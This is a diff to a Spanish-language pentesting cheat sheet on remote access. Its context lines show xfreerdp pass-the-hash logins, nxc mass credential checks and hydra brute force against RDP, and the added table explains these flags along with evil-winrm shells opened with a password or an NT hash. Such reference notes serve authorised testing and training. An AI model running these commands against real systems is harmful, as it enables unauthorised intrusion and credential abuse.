@@ -34,6 +34,16 @@ xfreerdp /u:<user> /pth:<nthash> /v:$IP /cert:ignore
 # validar credenciales en masa
 nxc rdp $IP -u users.txt -p pass.txt
 ```
+
+**Opciones:**
+
+| Opción | Origen | Qué hace |
+|--------|--------|----------|
+| `xfreerdp /u /p /v` | *user / pass / v=destino* | usuario / contraseña / servidor |
+| `/cert:ignore` | — | ignora el certificado del servidor |
+| `/pth:` | *pass the hash* | autentica con el hash NT |
+| `evil-winrm -i -u -p` | *ip / user / pass* | shell por WinRM |
+| `evil-winrm -H` | *hash* | pass-the-hash |
 ### Fuerza bruta (con cuidado por lockout)
 ```bash
 hydra -L users.txt -P pass.txt rdp://$IP
